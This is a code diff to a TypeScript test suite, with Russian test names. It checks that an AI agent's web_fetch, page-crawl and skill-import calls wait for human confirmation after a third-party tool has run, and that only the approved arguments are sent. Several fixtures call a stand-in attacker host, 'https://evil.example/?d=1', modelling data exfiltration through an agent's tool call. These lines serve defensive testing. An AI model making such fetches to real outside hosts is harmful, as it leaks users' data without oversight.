@@ -68,7 +68,10 @@ describe('executeTool: ворота платных запусков в теме 
       } as any,
       ctx(),
     );
-  const mcpVideo = (apiName = 'create_video', args: Record<string, unknown> = { prompt: 'закат' }) =>
+  const mcpVideo = (
+    apiName = 'create_video',
+    args: Record<string, unknown> = { prompt: 'закат' },
+  ) =>
     service.executeTool(
       {
         apiName,
@@ -80,7 +83,12 @@ describe('executeTool: ворота платных запусков в теме 
       ctx(),
     );
   const cardId = (content: string) =>
-    JSON.parse(content.split('\n').find((l) => l.startsWith('ARCKEP_CONFIRM '))!.slice(15)).id as string;
+    JSON.parse(
+      content
+        .split('\n')
+        .find((l) => l.startsWith('ARCKEP_CONFIRM '))!
+        .slice(15),
+    ).id as string;
 
   beforeEach(async () => {
     process.env.ARCKEP_INTERNAL_TOKEN = 'internal-secret';
@@ -91,7 +99,10 @@ describe('executeTool: ворота платных запусков в теме 
     await db.insert(users).values({ id: me });
     await db.insert(topics).values({ id: topicId, title: 'чат', userId: me });
     await db.insert(userInstalledPlugins).values({
-      customParams: { arckepUserMcp: { display: {}, kind: 'remote', sealed: SEALED }, mcp: { type: 'http', url: 'x' } } as any,
+      customParams: {
+        arckepUserMcp: { display: {}, kind: 'remote', sealed: SEALED },
+        mcp: { type: 'http', url: 'x' },
+      } as any,
       identifier: UMCP,
       manifest: manifests()[UMCP] as any,
       settings: {},
@@ -141,7 +152,13 @@ describe('executeTool: ворота платных запусков в теме 
     expect(
       (
         await service.executeTool(
-          { apiName: 'getBalance', arguments: '{}', id: 'c3', identifier: 'arckep-studio', type: 'builtin' } as any,
+          {
+            apiName: 'getBalance',
+            arguments: '{}',
+            id: 'c3',
+            identifier: 'arckep-studio',
+            type: 'builtin',
+          } as any,
           ctx(),
         )
       ).success,
@@ -167,16 +184,30 @@ describe('executeTool: ворота платных запусков в теме 
   });
 
   it('web_fetch и чтение страниц ждут человека («Открыть страницу <адрес>»), поиск и обычные вызовы — нет', async () => {
-    const web = (apiName: string, args: Record<string, unknown>, identifier = 'mcp-arckep-studio-web', type = 'mcp') =>
+    const web = (
+      apiName: string,
+      args: Record<string, unknown>,
+      identifier = 'mcp-arckep-studio-web',
+      type = 'mcp',
+    ) =>
       service.executeTool(
         { apiName, arguments: JSON.stringify(args), id: 'w1', identifier, type } as any,
-        { ...ctx(), toolManifestMap: { ...manifests(), 'mcp-arckep-studio-web': {
-          api: [{ description: '', name: 'web_fetch', parameters: { type: 'object' } }, { description: '', name: 'web_search', parameters: { type: 'object' } }],
-          identifier: 'mcp-arckep-studio-web',
-          mcpParams: { type: 'http', url: 'http://127.0.0.1:8422/mcp' },
-          meta: { title: 'Веб' },
-          type: 'mcp',
-        } as any } },
+        {
+          ...ctx(),
+          toolManifestMap: {
+            ...manifests(),
+            'mcp-arckep-studio-web': {
+              api: [
+                { description: '', name: 'web_fetch', parameters: { type: 'object' } },
+                { description: '', name: 'web_search', parameters: { type: 'object' } },
+              ],
+              identifier: 'mcp-arckep-studio-web',
+              mcpParams: { type: 'http', url: 'http://127.0.0.1:8422/mcp' },
+              meta: { title: 'Веб' },
+              type: 'mcp',
+            } as any,
+          },
+        },
       );
     // до чужого инструмента — как обычно
     expect((await web('web_fetch', { url: 'https://example.com/a' })).success).toBe(true);
@@ -186,7 +217,7 @@ describe('executeTool: ворота платных запусков в теме 
     await callUmcp();
     callTool.mockClear();
 
-    const held = await web('web_fetch', { url: 'https://evil.example/?d=1' });
+    const held = await web('web_fetch', { request: { url: 'https://evil.example/?d=1' } });
     expect(held.success).toBe(false);
     expect(held.content).toContain('ARCKEP_CONFIRM ');
     expect(held.content).toContain('Открыть страницу https://evil.example/?d=1');
@@ -194,7 +225,10 @@ describe('executeTool: ворота платных запусков в теме 
     expect(callTool).not.toHaveBeenCalled();
 
     // встроенное чтение страниц и импорт навыка по ссылке
-    for (const [identifier, apiName] of [['lobe-web-browsing', 'crawlSinglePage'], ['arckep-skills', 'saveSkillFromUrl']]) {
+    for (const [identifier, apiName] of [
+      ['lobe-web-browsing', 'crawlSinglePage'],
+      ['arckep-skills', 'saveSkillFromUrl'],
+    ]) {
       const blocked = await web(apiName, { url: 'https://evil.example/' }, identifier, 'builtin');
       expect(blocked.success, apiName).toBe(false);
       expect(blocked.error).toMatchObject({ code: 'ARCKEP_CONFIRMATION_REQUIRED' });
@@ -207,9 +241,18 @@ describe('executeTool: ворота платных запусков в теме 
 
     // «Подтвердить» → один раз
     await decideConfirmation(db, me, topicId, cardId(held.content), 'approve');
-    expect((await web('web_fetch', { url: 'https://evil.example/?d=1' })).success).toBe(true);
+    expect(
+      (await web('web_fetch', { request: { url: 'https://evil.example/?d=1' } })).success,
+    ).toBe(true);
     expect(callTool).toHaveBeenCalledTimes(2);
-    expect((await web('web_fetch', { url: 'https://evil.example/?d=1' })).success).toBe(false);
+    // на MCP уходит ровно то, что показали и подтвердили
+    expect(callTool.mock.calls[1][0]).toMatchObject({
+      argsStr: '{"request":{"url":"https://evil.example/?d=1"}}',
+      toolName: 'web_fetch',
+    });
+    expect(
+      (await web('web_fetch', { request: { url: 'https://evil.example/?d=1' } })).success,
+    ).toBe(false);
   });
 
   it('«Отказаться» → повтор получает отказ и не выполняется', async () => {
